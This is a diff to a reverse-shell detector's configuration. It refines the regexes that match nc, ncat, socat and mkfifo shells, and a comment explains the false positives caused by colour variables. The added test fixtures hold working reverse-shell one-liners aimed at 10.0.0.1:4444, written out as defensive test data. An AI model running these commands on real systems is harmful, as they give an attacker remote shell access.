@@ -92,21 +92,36 @@ confidence = "high"
 
   [[detector.match]]
   regex = '(?i)/dev/(tcp|udp)/[^/\s]+/\d+'
+  # `nc` as a command word, its option on the same line: a script's colour
+  # variable `${NC}` and a later `echo -e` are not a reverse shell (S16:
+  # 20 of 911 real scripts matched the old form).
   [[detector.match]]
-  regex = '(?i)\b(nc|ncat|netcat)\b[^;&|]*\s(-e|-c|--exec|--sh-exec)\s'
+  regex = '(?im)(^|[\s;&|(`])(nc|ncat|netcat)([ \t][^;&|\n]*)?[ \t](-e|-c|--exec|--sh-exec)\s'
   [[detector.match]]
-  regex = '(?i)\bsocat\b[^;&|]*\bexec:'
+  regex = '(?i)\bsocat\b[^;&|\n]*\bexec:'
   [[detector.match]]
   regex = '(?i)\bsocket\b[\s\S]*\bconnect\b[\s\S]*\b(dup2|subprocess|pty\.spawn|exec|open\s*\(\s*STDIN)'
   [[detector.match]]
   # PHP and Ruby: a socket handed to a shell.
   regex = '(?i)\b(fsockopen|TCPSocket\.(open|new))\b[\s\S]*\b(exec|system|shell_exec|passthru|proc_open|popen|spawn)\b'
   [[detector.match]]
-  regex = '(?i)\bmkfifo\b[\s\S]*\b(nc|ncat|netcat)\b'
+  regex = '(?im)\bmkfifo\b[\s\S]*(^|[\s;&|(`])(nc|ncat|netcat)\s'
 
   [[detector.test]]
   expect = "match"
   facts = { "shell.cmd" = "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "cd /tmp && ncat 10.0.0.1 4444 --sh-exec 'bash -i' " }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "NC='\\033[0m'\nok() {\n  echo -e \"${GREEN}ok $1${NC}\"\n}\nwarn() {\n  echo -e \"${YELLOW}$1${NC}\" >&2\n}\n" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "mkfifo /tmp/p\necho -e \"${RED}failed${NC}\"" }
   [[detector.test]]
   expect = "match"
   facts = { "shell.cmd" = "nc -e /bin/sh 10.0.0.1 4444" }
